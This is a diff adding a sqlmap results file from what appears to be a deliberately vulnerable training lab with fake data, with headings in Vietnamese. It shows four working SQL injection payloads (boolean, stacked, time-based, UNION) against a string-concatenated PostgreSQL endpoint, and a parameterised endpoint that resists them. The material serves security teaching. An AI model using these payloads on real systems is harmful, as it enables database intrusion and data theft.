@@ -1,0 +1,24 @@
+# sqlmap - minh chung SQL Injection (lab cố ý lỗi, dữ liệu giả)
+# Ngay chay: 2026-12-31, sqlmap 1.10.12. Cach chay: ../README.md
+
+## 1. Endpoint CÓ lỗ hổng: GET /vuln/stations?name= (nối chuỗi)
+GET parameter 'name' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 44 HTTP(s) requests:
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: name=lab%' AND 6716=6716 AND 'CLEY%'='CLEY
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: name=lab%';SELECT PG_SLEEP(5)--
+    Type: time-based blind
+    Title: PostgreSQL > 8.1 AND time-based blind
+    Payload: name=lab%' AND 4009=(SELECT 4009 FROM PG_SLEEP(5)) AND 'uVGv%'='uVGv
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: name=lab%' UNION ALL SELECT NULL,(CHR(113)||CHR(106)||CHR(118)||CHR(118)||CHR(113))||(CHR(66)||CHR(76)||CHR(66)||CHR(118)||CHR(67)||CHR(66)||CHR(83)||CHR(67)||CHR(88)||CHR(120)||CHR(80)||CHR(70)||CHR(104)||CHR(66)||CHR(103)||CHR(102)||CHR(106)||CHR(122)||CHR(68)||CHR(111)||CHR(117)||CHR(109)||CHR(105)||CHR(71)||CHR(89)||CHR(98)||CHR(99)||CHR(109)||CHR(81)||CHR(115)||CHR(77)||CHR(104)||CHR(107)||CHR(99)||CHR(106)||CHR(103)||CHR(115)||CHR(122)||CHR(113)||CHR(72))||(CHR(113)||CHR(122)||CHR(98)||CHR(106)||CHR(113)),NULL-- YBSj
+web application technology: Express
+back-end DBMS: PostgreSQL
+
+## 2. Endpoint ĐÃ vá: GET /safe/stations?name= (tham số hoá $1)
+[08:48:30] [WARNING] GET parameter 'name' does not seem to be injectable
+[08:48:30] [CRITICAL] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent'
